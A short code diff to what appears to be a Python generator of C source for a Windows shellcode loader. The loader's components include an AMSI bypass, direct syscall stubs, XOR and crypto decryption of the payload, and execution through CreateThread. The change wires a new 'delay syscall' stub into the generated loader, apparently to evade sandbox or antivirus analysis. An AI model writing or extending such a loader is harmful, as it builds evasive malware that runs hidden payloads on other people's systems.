@@ -13,7 +13,7 @@ from src.m3_loader.decode import (
     extract_decoded_data, generate_data_declarations,
     generate_decode_stub_basic, generate_crypto_stub, generate_xor_decrypt_stub
 )
-from src.m3_loader.syscall import generate_syscall_stub
+from src.m3_loader.syscall import generate_syscall_stub, generate_delay_syscall_stub
 from src.m3_loader.execute import generate_execute_stub_createthread
 from src.m3_loader.amsi import generate_amsi_bypass_stub
 from src.m3_loader.cleanup import generate_cleanup_stub
@@ -29,6 +29,7 @@ def generate_full_loader_source(ir: IRObject) -> str:
     decode_stub = generate_decode_stub_basic()
     crypto_stub = generate_crypto_stub()
     xor_stub = generate_xor_decrypt_stub()
+    delay_stub = generate_delay_syscall_stub()
     syscall_stub = generate_syscall_stub()
     amsi_stub = generate_amsi_bypass_stub()
     execute_stub = generate_execute_stub_createthread()
@@ -73,7 +74,7 @@ int main(void) {{
 #include <winternl.h>
 
 {decls}
-
+{delay_stub}
 {syscall_stub}
 {amsi_stub}
 {decode_stub}
